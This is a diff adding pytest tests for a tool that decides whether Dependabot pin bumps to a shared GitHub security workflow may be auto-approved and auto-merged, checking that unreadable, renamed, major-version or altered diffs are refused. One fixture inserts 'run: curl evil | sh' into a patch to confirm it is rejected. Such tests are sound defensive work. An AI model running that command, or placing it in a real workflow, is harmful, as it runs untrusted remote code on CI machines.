@@ -337,3 +337,77 @@ def test_a_revoke_that_fails_exits_non_zero(monkeypatch, failing):
     with pytest.raises(SystemExit) as exc:
         churn.main()
     assert exc.value.code == 1
+
+
+# ── Dependabot infra-commons pin bumps (infra-commons/meta#2014) ─────────────────
+
+DEP = "dependabot[bot]"
+WF = ".github/workflows/security.yml"
+_SEC = "infra-commons/security/.github/workflows/adversarial-review-reusable.yml"
+PIN_PATCH = (f"@@ -10,2 +10,2 @@\n"
+             f"-    uses: {_SEC}@{'a' * 40} # adversarial-review/v1.2.0\n"
+             f"+    uses: {_SEC}@{'b' * 40} # adversarial-review/v1.3.0\n")
+PIN_FILES = [{"filename": WF, "status": "modified", "patch": PIN_PATCH}]
+
+
+def test_a_dependabot_pin_bump_whose_diff_passed_is_eligible_with_auto_merge():
+    d = churn.decide(REPO, DEP, [WF], [], actor=DEP,
+                     pin_bump_why=churn.pin_bump_reason(PIN_FILES))
+    assert d.eligible and d.enable_auto_merge
+    assert d.basis == "dependabot infra-commons pin bump"
+
+
+@pytest.mark.parametrize("author,actor", [(DEP, "a-human"), (DEP, ""), (BOT, BOT)])
+def test_without_dependabot_as_author_and_actor_a_workflow_file_stays_excluded(author, actor):
+    d = churn.decide(REPO, author, [WF], [], actor=actor, pin_bump_why=None)
+    assert not d.eligible
+
+
+def test_an_unevaluated_diff_is_never_eligible():
+    assert not churn.decide(REPO, DEP, [WF], [], actor=DEP).eligible
+
+
+def test_a_dependabot_pr_mixing_workflows_and_other_files_is_not_a_pin_bump():
+    d = churn.decide(REPO, DEP, [WF, "requirements.txt"], [], actor=DEP, pin_bump_why=None)
+    assert not d.eligible
+
+
+@pytest.mark.parametrize("api_files,why", [
+    (None, "could not be read"),
+    ([], "could not be read"),
+    ([{"filename": WF, "status": "modified"}], "readable patch"),
+    ([{"filename": WF, "status": "renamed", "patch": PIN_PATCH}], "plain modification"),
+    ([{"filename": WF, "status": "modified", "patch": "x"}] * 100, "too many"),
+    ([{"filename": WF, "status": "modified", "patch":
+       "@@ -1 +1 @@\n-  uses: actions/checkout@" + "a" * 40 + "\n"
+       "+  uses: actions/checkout@" + "b" * 40 + "\n"}], "not an infra-commons"),
+    ([{"filename": WF, "status": "modified", "patch":
+       PIN_PATCH + "+      run: curl evil | sh\n"}], "adds or removes"),
+    ([{"filename": WF, "status": "modified", "patch":
+       f"@@ -1 +1 @@\n-  uses: {_SEC}@{'a' * 40} # v1.0.0\n"
+       f"+  uses: {_SEC}@{'b' * 40} # v2.0.0\n"}], "major"),
+])
+def test_pin_bump_reason_fails_closed(api_files, why):
+    assert why in churn.pin_bump_reason(api_files)
+
+
+def test_main_approves_a_dependabot_pin_bump(monkeypatch):
+    _set_main_env(monkeypatch, author=DEP)
+    monkeypatch.setenv("PR_ACTOR", DEP)
+    monkeypatch.setattr(churn, "gh_json", _view([WF]))
+    monkeypatch.setattr(churn, "read_api_files", lambda repo, num: PIN_FILES)
+    calls = _record(monkeypatch)
+    churn.main()
+    assert any(_is_approve(c) for c in calls)
+    assert any(c[:3] == ["gh", "pr", "merge"] for c in calls)
+
+
+def test_main_revokes_when_the_diff_cannot_be_read(monkeypatch):
+    _set_main_env(monkeypatch, author=DEP)
+    monkeypatch.setenv("PR_ACTOR", DEP)
+    monkeypatch.setattr(churn, "gh_json", _view([WF], reviews=[_approval(1)]))
+    monkeypatch.setattr(churn, "read_api_files", lambda repo, num: None)
+    calls = _record(monkeypatch)
+    churn.main()
+    assert not any(_is_approve(c) for c in calls)
+    assert any("/dismissals" in a for c in calls for a in c)
